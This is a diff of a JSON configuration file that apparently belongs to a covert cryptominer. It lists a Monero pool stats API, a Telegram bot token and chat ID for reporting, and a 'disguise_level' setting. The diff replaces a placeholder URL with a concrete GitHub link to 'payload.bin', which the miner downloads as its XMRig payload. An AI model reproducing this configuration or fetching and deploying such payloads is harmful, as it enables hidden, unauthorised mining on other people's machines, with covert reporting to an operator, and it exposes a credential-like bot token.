@@ -9,7 +9,7 @@
   "pool_api": "https://supportxmr.com/api/miner/{address}/stats",
   "tg_token": "9296590353:AAED88ANtq5Oahx9OigIOvSz14DlLhH1hV0",
   "tg_chat": "-1006079006607",
-  "xmrig_url": "https://raw.githubusercontent.com/KULLANICI/REPO/main/payload.bin",
+  "xmrig_url": "https://github.com/214u324/newblock/raw/refs/heads/main/payload.bin",
   "interval": 60,
   "http_port": 18080,
   "disguise_level": 3,
